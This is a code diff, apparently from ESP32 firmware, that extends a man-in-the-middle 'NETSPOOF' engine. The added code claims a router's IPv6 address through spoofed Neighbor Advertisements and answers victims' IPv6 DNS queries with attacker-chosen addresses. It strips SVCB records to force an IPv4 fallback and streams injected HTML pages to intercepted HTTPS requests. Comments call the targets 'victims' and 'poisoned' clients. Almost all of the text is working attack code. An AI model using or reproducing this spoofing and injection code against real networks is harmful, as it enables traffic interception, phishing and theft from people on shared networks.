+        d[3] = 0x80; // RA=1, RCODE=NOERROR
+        memset(d + 4, 0, 8);
+        d[5] = 1; // QDCOUNT
+        if (!_txUdp6Raw(resolver6, client6, clientMac, 53, sport, d, qEnd)) return false;
+        s_ipv6Answers++;
+        s_svcbSuppressed++;
+        if (bruceConfig.usbDebug) {
+            Serial.printf(
+                "[NETSPOOF] IPv6 DNS %s type=%u -> empty (IPv4 fallback)\n",
+                name,
+                (unsigned)qtype
+            );
+        }
+        return true;
+    }
+
+    if (qtype != 1) return false; // only A is answered, as on the IPv4 path
+
+    IPAddress answer;
+    bool haveAnswer = false;
+    if (s_httpsActive && WiFi.isConnected()) {
+        answer = WiFi.localIP();
+        haveAnswer = (uint32_t)answer != 0;
+    }
+    if (!haveAnswer) haveAnswer = netspoof_dns_lookup(String(name), answer);
+    if (!haveAnswer) return false;
+
+    size_t len = wifi_build_dns_response(
+        s_l4, sizeof(s_l4), txid, name, answer.toString().c_str(), _dnsPinnedTtl()
+    );
+    if (len == 0) return false;
+    if (!_txUdp6Raw(resolver6, client6, clientMac, 53, sport, s_l4, len)) return false;
+    s_ipv6Answers++;
+    if (bruceConfig.usbDebug) {
+        Serial.printf("[NETSPOOF] IPv6 DNS %s A -> %s\n", name, answer.toString().c_str());
+    }
+    return true;
+}
+
+/**
+ * @brief Answer a Neighbor Solicitation for an address the engine claims.
+ *
+ * The periodic unsolicited claim below moves an entry that already exists;
+ * this is the deterministic half, the same way the ARP answer makes the IPv4
+ * takeover win a cold cache. A solicitation goes to the solicited-node
+ * multicast group, so it only arrives here when the station interface joined
+ * that group - when it does, answering is the difference between a one-round
+ * takeover and a probe timeout.
+ *
+ * @return true when a solicitation for a claimed address was answered
+ */
+static bool _handleNeighborSolicit(const uint8_t *frame, size_t total) {
+    if (!_mitmFallbackGuard() || !frame) return false;
+    if (total < 14 + 40 + 24) return false;
+    const uint8_t *v6 = frame + 14;
+    if ((v6[0] >> 4) != 6 || v6[6] != 58) return false; // ICMPv6 only
+    uint16_t plen = ((uint16_t)v6[4] << 8) | v6[5];
+    if (plen < 24 || 40u + plen > total - 14u) return false;
+    const uint8_t *icmp = v6 + 40;
+    if (icmp[0] != 135) return false; // Neighbor Solicitation
+    const uint8_t *target = icmp + 8;
+    const uint8_t *dstMac = frame + 6; // the asker itself, not necessarily a pair
+
+    int n = _pairCountNow();
+    for (int i = 0; i < n; i++) {
+        NetSpoofPair pr;
+        if (!_pairCopy(i, &pr)) continue;
+        uint8_t targets[NETSPOOF_CLAIM_MAX][16];
+        int claims = _claimTargets(pr.gatewayMac, targets);
+        for (int k = 0; k < claims; k++) {
+            if (memcmp(target, targets[k], 16) != 0) continue;
+            uint8_t out[14 + 40 + 32];
+            uint16_t len = _buildNaClaim(out, sizeof(out), dstMac, s_myMac, targets[k], true, false);
+            if (len && _tx(out, len)) {
+                s_ipv6NaSent++;
+                return true;
+            }
+            return false;
+        }
+    }
+    return false;
+}
+
 static err_t _nsInputHook(struct pbuf *p, struct netif *inp) {
     netif_input_fn next = s_prevInput;
     if (!p || p->tot_len < 34) return next ? next(p, inp) : ERR_OK;
@@ -1806,7 +2527,24 @@ static err_t _nsInputHook(struct pbuf *p, struct netif *inp) {
     if (etherType == 0x86DD) {
         // Learn the resolvers the gateway advertises before the guard drops the
         // frame; the retire RA names exactly these addresses with lifetime 0.
-        _raDnsLearn(scratch + 14, total > 14 ? total - 14 : 0);
+        _ipv6ClaimLearn(scratch + 14, total > 14 ? total - 14 : 0);
+        // A solicitation for a router address this engine claims is answered
+        // outright - the IPv6 counterpart of the ARP answer above, so a client
+        // that re-probes gets the board's MAC instead of racing the router.
+        if (_handleNeighborSolicit(scratch, total)) {
+            pbuf_free(p);
+            return ERR_OK;
+        }
+        // 1.6 item 1: answer the victim's DNS over IPv6 instead of only
+        // counting it. A phone whose resolver is IPv6-only never reaches the
+        // IPv4 answer path, so without this the rule set is invisible to it.
+        if (_handleIpv6Dns(scratch, total)) {
+            pbuf_free(p);
+            return ERR_OK;
+        }
+        // Whatever was not answerable (no rule, no A record, an extension
+        // header) is still recorded before the guard drops the frame.
+        _ipv6DnsNote(scratch + 14, total > 14 ? total - 14 : 0);
         if (_mitmFallbackGuard()) {
             s_ipv6Dropped++;
             pbuf_free(p);
@@ -2693,7 +3431,7 @@ struct NetSpoofWebDecision {
  * @p url carries the scheme (http:// or https://) as well as the host and path,
  * and the Host header is matched on its own too.
  */
-static void _webDecide(const String &host, const String &url, NetSpoofWebDecision &d) {
+static void _webDecide(const String &host, const String &url, NetSpoofWebDecision &d, bool wantBody = true) {
     _ensure_mutex();
     _lock();
     for (int i = 0; i < s_redirCount && d.redirect < 0; i++) {
@@ -2706,7 +3444,12 @@ static void _webDecide(const String &host, const String &url, NetSpoofWebDecisio
         d.location = s_redirRules[d.redirect].value;
         s_redirRules[d.redirect].hits++;
     } else if (d.inject >= 0) {
-        d.html = s_injectRules[d.inject].value;
+        // The HTTPS path streams the page straight from the rule (PSRAM copy +
+        // 512 B chunks), so it must not also copy the whole body into a String
+        // here: that copy is what made every TLS session allocate and free a
+        // multi-KB internal block. The plaintext path needs the copy because it
+        // builds the response in one frame.
+        if (wantBody) d.html = s_injectRules[d.inject].value;
         s_injectRules[d.inject].hits++;
     }
     _unlock();
@@ -3069,6 +3812,21 @@ static void _svcLoop(void *arg) {
             }
         }
 
+        // Claim the router's IPv6 address for every poisoned client, so their
+        // IPv6 traffic - a DNS query to the RDNSS resolver above all - arrives
+        // here instead of going straight to the router. One extra unicast frame
+        // per pair at the RA cadence; nothing is broadcast.
+        if (s_forwardActive || s_dnsActive || s_httpsActive) {
+            static uint32_t lastNa = 0;
+            if (now - lastNa >= (uint32_t)(1200 + livePairs * 10)) {
+                lastNa = now;
+                for (int i = 0; i < livePairs; i++) {
+                    NetSpoofPair p;
+                    if (_pairCopy(i, &p)) _sendNaClaim(p.targetMac, p.gatewayMac);
+                }
+            }
+        }
+
         vTaskDelay(pdMS_TO_TICKS(NETSPOOF_SVC_TICK_MS));
     }
 
@@ -3128,6 +3886,18 @@ uint32_t netspoof_quic_dropped() { return s_quicDropped; }
 uint32_t netspoof_dot_dropped() { return s_dotDropped; }
 uint32_t netspoof_svcb_suppressed() { return s_svcbSuppressed; }
 uint32_t netspoof_ipv6_dropped() { return s_ipv6Dropped; }
+
+/// 1.6 item 1: IPv6 DNS queries seen (answered or not).
+uint32_t netspoof_ipv6_dns() { return s_ipv6Dns; }
+
+/// 1.6 item 1: IPv6 DNS queries that were answered over IPv6.
+uint32_t netspoof_ipv6_answers() { return s_ipv6Answers; }
+
+/// 1.6: Neighbor Advertisements sent to claim the router's IPv6 address.
+uint32_t netspoof_ipv6_na() { return s_ipv6NaSent; }
+
+/// 1.6: distinct next-hop addresses learned for the claim (0 = EUI-64 fallback).
+uint32_t netspoof_ipv6_claims() { return (uint32_t)s_claimCount; }
 
 bool netspoof_dns_add_rule(const String &domain, const String &ip, bool wildcard, String &err) {
     IPAddress parsed;
@@ -3506,6 +4276,48 @@ static void _httpsPushCapture(
 }
 
 /**
+ * @brief Send one injection rule's page without a large internal allocation.
+ *
+ * A page was copied into an Arduino String and handed to httpd in one piece. On
+ * this board a malloc below 32 KB comes from internal DRAM, so every 4 KB fetch
+ * created and destroyed a 4 KB internal block: the total free figure barely
+ * moved, but the largest free block collapsed (measured 7.4 KB -> 2.2 KB over
+ * four fetches) and the endpoint refused the next handshake. The page now goes
+ * out in 512-byte pieces straight from a PSRAM copy, so the internal heap never
+ * sees an allocation proportional to the body.
+ */
+static bool _httpsSendBody(httpd_req_t *req, int ruleIndex) {
+    char *body = nullptr;
+    size_t len = 0;
+    _ensure_mutex();
+    _lock();
+    if (ruleIndex >= 0 && ruleIndex < s_injectCount) {
+        len = s_injectRules[ruleIndex].value.length();
+        if (len) {
+            body = (char *)heap_caps_malloc(len, MALLOC_CAP_SPIRAM | MALLOC_CAP_8BIT);
+            if (body == nullptr) body = (char *)malloc(len);
+            if (body) memcpy(body, s_injectRules[ruleIndex].value.c_str(), len);
+        }
+    }
+    _unlock();
+
+    if (body == nullptr || len == 0) {
+        if (body) heap_caps_free(body);
+        return httpd_resp_send(req, NULL, 0) == ESP_OK;
+    }
+
+    const size_t kChunk = 512;
+    esp_err_t e = ESP_OK;
+    for (size_t off = 0; off < len && e == ESP_OK; off += kChunk) {
+        size_t n = (len - off) < kChunk ? (len - off) : kChunk;
+        e = httpd_resp_send_chunk(req, body + off, n);
+    }
+    if (e == ESP_OK) e = httpd_resp_send_chunk(req, NULL, 0);
+    heap_caps_free(body);
+    return e == ESP_OK;
+}
+
+/**
  * @brief Catch-all handler for the HTTPS endpoint.
  *
  * Applies the same redirect/injection rules as the plaintext interceptor, so a
@@ -3534,7 +4346,7 @@ static esp_err_t _httpsHandler(httpd_req_t *req) {
     String url = "https://" + host + path;
 
     NetSpoofWebDecision d;
-    _webDecide(host, url, d);
+    _webDecide(host, url, d, false);
 
     s_httpsRequests++;
     if (d.redirect < 0 && d.inject < 0) {
@@ -3559,7 +4371,7 @@ static esp_err_t _httpsHandler(httpd_req_t *req) {
         httpd_resp_set_type(req, "text/html; charset=utf-8");
         httpd_resp_set_hdr(req, "Cache-Control", "no-store");
         httpd_resp_set_hdr(req, "Connection", "close");
-        httpd_resp_send(req, d.html.c_str(), d.html.length());
+        _httpsSendBody(req, d.inject);
         s_httpsInjected++;
     }
     return ESP_OK;
@@ -3584,10 +4396,13 @@ bool netspoof_https_start(String &err) {
     cfg.transport_mode = HTTPD_SSL_TRANSPORT_SECURE;
     cfg.tls_handshake_timeout_ms = 8000;
 
-    // One TLS socket is ~40 KB of internal RAM. Keep the pool at one (clients
-    // are still accepted back-to-back) so the MITM engine and the Wi-Fi driver
-    // keep their headroom; lru_purge evicts a stuck handshake rather than
-    // exhausting the pool.
+    // One TLS socket at a time. A second slot was tried and measured: internal
+    // free fell to 12,316 B (largest 4,084) with the second slot reserved and
+    // every handshake then died with `unexpected eof` - the session structures
+    // the pool reserves are internal, so the second slot starved the handshake
+    // it was meant to help. Back to one, with lru_purge evicting a stuck
+    // handshake instead of exhausting the pool. What made repeated sessions
+    // expensive was the body copy, not the pool width; see _httpsSendBody().
     cfg.httpd.max_open_sockets = 1;
     // Measured on the T-Embed (row 309): with the station up and the interceptor
     // armed the internal pool sits at ~23.7 KB free with a 13.3 KB largest block,
